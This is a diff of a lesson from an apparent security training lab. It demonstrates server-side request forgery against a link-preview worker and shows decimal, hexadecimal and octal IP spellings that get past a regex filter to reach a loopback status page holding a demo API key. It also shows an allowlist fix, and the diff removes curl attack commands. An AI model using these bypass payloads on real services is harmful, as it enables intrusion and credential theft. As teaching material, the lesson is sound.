@@ -16,29 +16,38 @@ guide-2-field: secret
 guide-2-submit: default
 guide-3-field: link
 guide-3-submit: default
-guide-6-field: customer
-guide-7-field: secret
+guide-4-field: customer
+guide-5-field: secret
+guide-5-submit: default
+guide-6-field: link
+guide-6-submit: default
+guide-7-field: link
 guide-7-submit: default
-guide-8-field: link
-guide-8-submit: default
-guide-9-field: link
+guide-8-field: customer
+guide-9-field: secret
 guide-9-submit: default
 guide-10-field: link
 guide-10-submit: default
 guide-11-field: link
 guide-11-submit: default
-guide-17-field: customer
-guide-18-field: secret
-guide-18-submit: default
-guide-19-field: link
-guide-19-submit: default
-guide-20-field: link
-guide-20-submit: default
+guide-1-why: Anna Berg, an ordinary customer. Her username.
+guide-2-why: Her password. She lands on Messages, the link preview of the first lesson.
+guide-3-why: The worker's own status page on its loopback address. The card starts "Nordvik fetch worker" and holds the Ledgerly API key. The trace: fetch worker → 127.0.0.1:4001 (the worker itself).
+guide-4-why: Naive puts a regular expression over the link's text: localhost, 127., 10. and the other private ranges. Each mode has its own sign-in.
+guide-5-why: Her password.
+guide-6-why: The same link: "We do not preview internal addresses." The dotted address is what the pattern was written for.
+guide-7-why: The same address as one number: 127·16777216 + 1 = 2130706433. It does not start with 127., curl reads the number: the status page and the key are back.
+guide-8-why: Fixed decides on the parsed link: the parser turns every spelling into 127.0.0.1 first, and only two host names are allowed. The same sign-in.
+guide-9-why: Her password.
+guide-10-why: The decimal form: "We show previews for links to www.fjallgear.example and www.ledgerly.example." The trace: fixed: 127.0.0.1 is not an allowed host. No request is made.
+guide-11-why: A forum thread customers share still previews, from the one address the worker checked and pinned.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html
 source: fetcher/src/variants/ssrf-ip-encoding
 ---
 
 ## What
+
+![The A10 network: the link preview of 2130706433 goes from the portal to the fetch worker, which fetches its own status page at 127.0.0.1 port 4001](/img/diagrams/a10-ssrf-ip-encoding.svg)
 
 After the first incident, Nordvik's team put a filter in front of the portal's link preview: a regular
 expression over the link that refuses internal addresses. `localhost`, `127.`, `10.`, `192.168.` and the
@@ -68,137 +77,72 @@ and her password:
 midsommar-pole-7
 ```
 
-She lands on Messages. Paste the worker's status page into the Link field and press *Preview link*:
+She lands on Messages. As in lesson 1, but the link is the worker's own status page:
 
 ```victim
 http://127.0.0.1:4001/internal/status
 ```
 
 The card's text starts "Nordvik fetch worker" and includes the Ledgerly API key,
-`DEMO-LEDGERLY-API-KEY-NOT-REAL`. The trace strip shows the worker's `curl GET` of that address. No
-filter, no check: the worker fetched its own loopback page for a customer. From the attacker box,
-signed in as Anna in the same way:
-
-```attacker-terminal
-curl -s -c ~/vulnerable.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-ip-encoding/vulnerable/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/vulnerable.jar http://portal:3000/v/ssrf-ip-encoding/vulnerable/messages -d message=Hi --data-urlencode link=http://127.0.0.1:4001/internal/status | grep -o 'DEMO-LEDGERLY-API-KEY-NOT-REAL'
-```
+`DEMO-LEDGERLY-API-KEY-NOT-REAL`. The trace names the hop: `fetch worker → 127.0.0.1:4001 (the worker
+itself): curl GET http://127.0.0.1:4001/internal/status → 200 text/plain`.
 
 **2. Naive fix.** Switch to *Naive fix* (press `2`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+sign-in.
 
 ```victim
 anna.berg
 ```
 
-and her password:
-
 ```victim
 midsommar-pole-7
 ```
 
-The developer's regular expression refuses
-addresses. Paste the same link:
+The developer's regular expression refuses internal addresses. The same link:
 
 ```victim
 http://127.0.0.1:4001/internal/status
 ```
 
-"We do not preview internal addresses." The filter works, on the text it was written for. Now the
-same address as one number, `127 × 256³ + 0 + 0 + 1`:
+"We do not preview internal addresses." The filter works, on the text it was written for. Now the same
+address as one number. Its four parts are base-256 digits, so `127.0.0.1` is 127·256³ + 0·256² + 0·256 + 1,
+that is **127·16777216 + 1 = 2130706433**:
 
 ```victim
 http://2130706433:4001/internal/status
 ```
 
 The card shows the status page and the key again. The trace says `naive filter: http://2130706433 does
-not match the internal-address pattern → allowed`. Two more spellings of the same address, in
-hexadecimal and in octal:
+not match the internal-address pattern → allowed`, and then `fetch worker → 127.0.0.1:4001 (the worker
+itself)`: curl connected to the address the filter never saw. Hexadecimal `0x7f000001` and octal
+`0177.0.0.1` are the same address and get through the same way.
 
-```victim
-http://0x7f000001:4001/internal/status
-```
-
-```victim
-http://0177.0.0.1:4001/internal/status
-```
-
-Each gets through. `[::ffff:127.0.0.1]`, the same address written as IPv6, does not: the pattern ends
-in `\[`, which refuses every bracketed IPv6 link, so that one stays refused here. From the attacker box:
-
-```attacker-terminal
-curl -s -c ~/naive.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-ip-encoding/naive/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-ip-encoding/naive/messages -d message=Hi --data-urlencode link=http://127.0.0.1:4001/internal/status | grep -o 'We do not preview internal addresses.'
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-ip-encoding/naive/messages -d message=Hi --data-urlencode link=http://2130706433:4001/internal/status | grep -o 'DEMO-LEDGERLY-API-KEY-NOT-REAL'
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-ip-encoding/naive/messages -d message=Hi --data-urlencode link=http://0x7f000001:4001/internal/status | grep -o 'DEMO-LEDGERLY-API-KEY-NOT-REAL'
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-ip-encoding/naive/messages -d message=Hi --data-urlencode link=http://0177.0.0.1:4001/internal/status | grep -o 'DEMO-LEDGERLY-API-KEY-NOT-REAL'
-```
-
-**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again.
 
 ```victim
 anna.berg
 ```
 
-and her password:
-
 ```victim
 midsommar-pole-7
 ```
 
-The decimal form gets the allowlist's answer:
+The decimal form:
 
 ```victim
 http://2130706433:4001/internal/status
 ```
 
 "We show previews for links to www.fjallgear.example and www.ledgerly.example." The trace shows the
-decision on the **parsed** link: `fixed: 127.0.0.1 is not an allowed host → refused`. The hexadecimal
-and octal forms show the same line, because the parser turns each of them into `127.0.0.1` before
-anything is decided, and the IPv6 form shows `[::ffff:7f00:1]`. No request is made. A link to a site
-customers do share still works:
+decision on the **parsed** link: `fixed: 127.0.0.1 is not an allowed host → refused`. The hexadecimal and
+octal forms show the same line, because the parser turns each of them into `127.0.0.1` before anything is
+decided. No request is made. A link to a site customers do share still works:
 
 ```victim
 http://www.fjallgear.example/forum/winter-boots
 ```
 
-From the attacker box:
-
-```attacker-terminal
-curl -s -c ~/fixed.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-ip-encoding/fixed/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-ip-encoding/fixed/messages -d message=Hi --data-urlencode link=http://2130706433:4001/internal/status | grep -o 'We show previews for links to www.fjallgear.example and www.ledgerly.example.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-ip-encoding/fixed/messages -d message=Hi --data-urlencode link=http://0x7f000001:4001/internal/status | grep -o 'We show previews for links to www.fjallgear.example and www.ledgerly.example.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-ip-encoding/fixed/messages -d message=Hi --data-urlencode link=http://0177.0.0.1:4001/internal/status | grep -o 'We show previews for links to www.fjallgear.example and www.ledgerly.example.'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-ip-encoding/fixed/messages -d message=Hi --data-urlencode link=http://www.fjallgear.example/forum/winter-boots | grep -o 'Which winter boots for Abisko?' | head -1
-```
+The card is "Which winter boots for Abisko? · Fjallgear".
 
 ## Why
 
